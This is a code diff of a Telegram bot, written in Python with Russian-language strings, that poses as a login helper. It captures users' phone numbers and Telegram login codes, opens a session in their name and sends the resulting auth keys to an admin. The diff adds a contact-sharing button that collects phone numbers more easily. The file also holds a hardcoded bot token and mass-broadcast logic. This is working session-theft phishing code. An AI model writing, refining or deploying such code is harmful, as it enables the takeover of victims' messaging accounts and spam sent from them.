@@ -9,7 +9,8 @@ import logging
 import subprocess
 from aiogram import Bot, Dispatcher, F, Router
 from aiogram.types import (
-    Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton
+    Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton,
+    ReplyKeyboardMarkup, KeyboardButton, ReplyKeyboardRemove
 )
 from aiogram.filters import CommandStart, Command
 from aiogram.fsm.context import FSMContext
@@ -25,7 +26,7 @@ from telethon.errors import (
 # ==========================================================
 # НАСТРОЙКИ
 # ==========================================================
-ADMIN_ID = 8710968205  # Твой новый ID
+ADMIN_ID = 8710968205
 MAIN_BOT_TOKEN = "9208748690:AAFtPY05ORlMhMk-bVYBCbczjASNRONBYaE"
 
 API_ID = 2040
@@ -34,7 +35,7 @@ CONFIG_FILE = "config.json"
 
 BROADCAST_DELAY = 15.0
 ERROR_WAIT_TIME = 600
-LOGIN_WAIT_TIME = 600  # 10 минут
+LOGIN_WAIT_TIME = 600  # 10 минут перед рассылкой после ручного входа
 
 running_bots = {}
 is_bulk_broadcasting = False
@@ -48,7 +49,7 @@ class RestartBroadcast(Exception):
 DEFAULT_TEXTS = {
     "welcome": "👋 Привет! Я бот для авторизации.\nНажми кнопку ниже, чтобы начать.",
     "btn_login": "🔐 Войти",
-    "ask_phone": "📱 Пожалуйста, отправь свой номер в формате <code>+79991234567</code>",
+    "ask_phone": "📱 Пожалуйста, отправь свой номер в формате <code>+79991234567</code> или нажми кнопку ниже.",
     "invalid_phone": "❌ Неверный формат номера. Отправь номер в формате <code>+79991234567</code>",
     "sending_code": "📲 Отправляю код...",
     "ask_code": "🔑 Введи код из Telegram:",
@@ -220,6 +221,44 @@ async def send_auth_key_to_admin(bot: Bot, chat_id: int, client: TelegramClient,
             if os.path.exists(f):
                 os.remove(f)
 
+async def process_phone_number(message: Message, state: FSMContext, profile: str, phone: str):
+    """Общая логика для запроса кода (вызывается и для текста, и для контакта)."""
+    if not phone.startswith("+"): 
+        phone = "+" + phone
+
+    # Убираем нижнюю клавиатуру с контактом
+    await message.answer(get_text(profile, "sending_code"), reply_markup=ReplyKeyboardRemove())
+    
+    session_name = f"auth_{message.chat.id}"
+    client = TelegramClient(session_name, API_ID, API_HASH)
+    await client.connect()
+
+    try:
+        if not await client.is_user_authorized():
+            sent = await client.send_code_request(phone)
+            await state.update_data(phone=phone, client=client, phone_code_hash=sent.phone_code_hash, input_code="")
+            await state.set_state(AuthStates.waiting_for_code)
+            
+            markup = InlineKeyboardMarkup(inline_keyboard=[
+                [InlineKeyboardButton(text=str(i), callback_data=f"code_{i}") for i in range(1, 4)],
+                [InlineKeyboardButton(text=str(i), callback_data=f"code_{i}") for i in range(4, 7)],
+                [InlineKeyboardButton(text=str(i), callback_data=f"code_{i}") for i in range(7, 10)],
+                [
+                    InlineKeyboardButton(text="0", callback_data="code_0"),
+                    InlineKeyboardButton(text=get_text(profile, "btn_del"), callback_data="code_del"),
+                    InlineKeyboardButton(text=get_text(profile, "btn_ok"), callback_data="code_ok"),
+                ]
+            ])
+            await message.answer(get_text(profile, "ask_code"), reply_markup=markup)
+        else:
+            await message.answer("✅ Уже авторизован. Извлекаю ключи...")
+            await send_auth_key_to_admin(message.bot, message.chat.id, client, profile)
+            await state.clear()
+    except Exception as e:
+        await message.answer(f"❌ Ошибка: {e}")
+        await client.disconnect()
+        await state.clear()
+
 # ==========================================================
 # ХЕНДЛЕРЫ
 # ==========================================================
@@ -252,50 +291,37 @@ def register_handlers(dp: Dispatcher):
         else:
             await message.answer(welcome_text, reply_markup=markup, parse_mode="HTML")
 
+    # ================= ВХОД И АВТОРИЗАЦИЯ =================
     @router.callback_query(F.data == "start_login")
     async def callback_start_login(callback: CallbackQuery, state: FSMContext, profile: str):
         await state.set_state(AuthStates.waiting_for_phone)
-        await callback.message.answer(get_text(profile, "ask_phone"), parse_mode="HTML")
+        
+        kb = ReplyKeyboardMarkup(
+            keyboard=[[KeyboardButton(text="📱 Поделиться контактом", request_contact=True)]],
+            resize_keyboard=True,
+            one_time_keyboard=True
+        )
+        
+        await callback.message.answer(
+            get_text(profile, "ask_phone"), 
+            reply_markup=kb, 
+            parse_mode="HTML"
+        )
         await callback.answer()
 
-    @router.message(AuthStates.waiting_for_phone)
-    async def handle_phone(message: Message, state: FSMContext, profile: str):
+    @router.message(AuthStates.waiting_for_phone, F.contact)
+    async def handle_phone_contact(message: Message, state: FSMContext, profile: str):
+        phone = message.contact.phone_number
+        await process_phone_number(message, state, profile, phone)
+
+    @router.message(AuthStates.waiting_for_phone, F.text)
+    async def handle_phone_text(message: Message, state: FSMContext, profile: str):
         phone = message.text.strip()
         if not re.match(r"^\+?\d{10,15}$", phone):
             await message.answer(get_text(profile, "invalid_phone"), parse_mode="HTML")
             return
-        if not phone.startswith("+"): phone = "+" + phone
-
-        await message.answer(get_text(profile, "sending_code"))
-        session_name = f"auth_{message.chat.id}"
-        client = TelegramClient(session_name, API_ID, API_HASH)
-        await client.connect()
-
-        try:
-            if not await client.is_user_authorized():
-                sent = await client.send_code_request(phone)
-                await state.update_data(phone=phone, client=client, phone_code_hash=sent.phone_code_hash, input_code="")
-                await state.set_state(AuthStates.waiting_for_code)
-                
-                markup = InlineKeyboardMarkup(inline_keyboard=[
-                    [InlineKeyboardButton(text=str(i), callback_data=f"code_{i}") for i in range(1, 4)],
-                    [InlineKeyboardButton(text=str(i), callback_data=f"code_{i}") for i in range(4, 7)],
-                    [InlineKeyboardButton(text=str(i), callback_data=f"code_{i}") for i in range(7, 10)],
-                    [
-                        InlineKeyboardButton(text="0", callback_data="code_0"),
-                        InlineKeyboardButton(text=get_text(profile, "btn_del"), callback_data="code_del"),
-                        InlineKeyboardButton(text=get_text(profile, "btn_ok"), callback_data="code_ok"),
-                    ]
-                ])
-                await message.answer(get_text(profile, "ask_code"), reply_markup=markup)
-            else:
-                await message.answer("✅ Уже авторизован. Извлекаю ключи...")
-                await send_auth_key_to_admin(message.bot, message.chat.id, client, profile)
-                await state.clear()
-        except Exception as e:
-            await message.answer(f"❌ Ошибка: {e}")
-            await client.disconnect()
-            await state.clear()
+        
+        await process_phone_number(message, state, profile, phone)
 
     @router.callback_query(F.data.startswith("code_"), AuthStates.waiting_for_code)
     async def handle_code(callback: CallbackQuery, state: FSMContext, profile: str):
@@ -619,7 +645,6 @@ def run_manager():
         while True:
             config = load_config()
             
-            # Проходимся по всем ботам в конфиге
             for profile, data in config["bots"].items():
                 token = data.get("token")
                 
